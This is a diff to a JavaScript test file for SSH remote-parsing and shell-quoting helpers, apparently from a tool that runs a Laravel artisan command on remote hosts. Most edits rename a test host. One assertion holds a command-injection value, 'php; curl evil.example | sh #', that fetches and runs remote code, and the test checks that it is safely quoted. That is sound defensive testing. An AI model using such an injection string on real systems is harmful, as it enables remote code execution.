@@ -36,11 +36,11 @@ test('parseRemote validates hosts, ports, IPv6 and spaced paths', () => {
   assert.equal(parseRemote('ssh://host/%00app'), null);
   assert.equal(parseRemote('ssh://host/%0aapp'), null);
 
-  assert.equal(parseRemote('ssh://user@alfred/repos/app/').shorthand, 'ssh://user@alfred/repos/app');
+  assert.equal(parseRemote('ssh://user@builder/repos/app/').shorthand, 'ssh://user@builder/repos/app');
   assert.equal(parseRemote('ssh://2001:db8::1/repos/app').host, '2001:db8::1');
   assert.equal(parseRemote('ssh://[2001:db8::1]/repos/app').host, '2001:db8::1');
   assert.equal(parseRemote('ssh://[2001:db8::1]:2222/repos/app').port, 2222);
-  assert.equal(parseRemote('ssh://alfred:2222/repos/app').port, 2222);
+  assert.equal(parseRemote('ssh://builder:2222/repos/app').port, 2222);
   assert.equal(parseRemote('ssh://deploy@example.test:2222/srv/app').destination, 'deploy@example.test');
   assert.deepEqual(
     sshArgs(parseRemote('ssh://deploy@example.test:2222/srv/app').destination, 'true', 2222).slice(-3),
@@ -48,20 +48,20 @@ test('parseRemote validates hosts, ports, IPv6 and spaced paths', () => {
   );
   assert.equal(parseRemote('ssh://[:]/srv/app'), null);
   assert.equal(parseRemote('ssh://[not-ipv6]/srv/app'), null);
-  assert.equal(parseRemote('SSH://alfred/repos/app').host, 'alfred');
-  assert.equal(parseRemote('ssh://alfred/repos/my app').dir, '/repos/my app');
-  assert.equal(parseRemote('ssh://alfred/repos/my%20app').dir, '/repos/my app');
-  assert.equal(parseRemote('ssh://alfred/repos/app').shorthand, 'ssh://alfred/repos/app');
+  assert.equal(parseRemote('SSH://builder/repos/app').host, 'builder');
+  assert.equal(parseRemote('ssh://builder/repos/my app').dir, '/repos/my app');
+  assert.equal(parseRemote('ssh://builder/repos/my%20app').dir, '/repos/my app');
+  assert.equal(parseRemote('ssh://builder/repos/app').shorthand, 'ssh://builder/repos/app');
 });
 
 test('sshArgs cannot be tricked into an ssh option and carries safe defaults', () => {
-  const args = sshArgs('alfred', 'echo ok');
-  assert.deepEqual(args.slice(-3), ['--', 'alfred', 'echo ok']);
+  const args = sshArgs('builder', 'echo ok');
+  assert.deepEqual(args.slice(-3), ['--', 'builder', 'echo ok']);
   assert.ok(args.includes('BatchMode=yes'));
   assert.ok(args.includes('ServerAliveInterval=15'));
   assert.ok(args.includes('ForwardAgent=no'));
-  const withPort = sshArgs('alfred', 'echo ok', 2222);
-  assert.deepEqual(withPort.slice(-6), ['-p', '2222', '-T', '--', 'alfred', 'echo ok']);
+  const withPort = sshArgs('builder', 'echo ok', 2222);
+  assert.deepEqual(withPort.slice(-6), ['-p', '2222', '-T', '--', 'builder', 'echo ok']);
 });
 
 test('shellQuote handles quotes and shell metacharacters', () => {
@@ -94,17 +94,17 @@ test('remoteBoostCommand quotes configured PATH and PHP values', (t) => {
   assert.equal(remoteBoostCommand('/srv/app'), "cd '/srv/app' && 'php; curl evil.example | sh #' artisan boost:mcp");
 
   process.env.BOOST_SSH_PHP = 'php';
-  process.env.BOOST_SSH_PATH = '$HOME/.local/share/lerd/bin';
+  process.env.BOOST_SSH_PATH = '$HOME/.local/bin';
   assert.equal(
     remoteBoostCommand('/srv/app'),
-    "cd '/srv/app' && export PATH=\"$HOME/\"'.local/share/lerd/bin':\"$PATH\" && 'php' artisan boost:mcp",
+    "cd '/srv/app' && export PATH=\"$HOME/\"'.local/bin':\"$PATH\" && 'php' artisan boost:mcp",
   );
 });
 
 test('projectAliases has a null prototype and parses pairs', () => {
-  const aliases = projectAliases({ BOOST_ALIASES: 'acme=acme-app; remote=ssh://alfred/repos/app\nbad' });
+  const aliases = projectAliases({ BOOST_ALIASES: 'acme=acme-app; remote=ssh://builder/repos/app\nbad' });
   assert.equal(aliases.acme, 'acme-app');
-  assert.equal(aliases.remote, 'ssh://alfred/repos/app');
+  assert.equal(aliases.remote, 'ssh://builder/repos/app');
   assert.equal(Object.getPrototypeOf(aliases), null);
   assert.equal(aliases.constructor, undefined);
 });
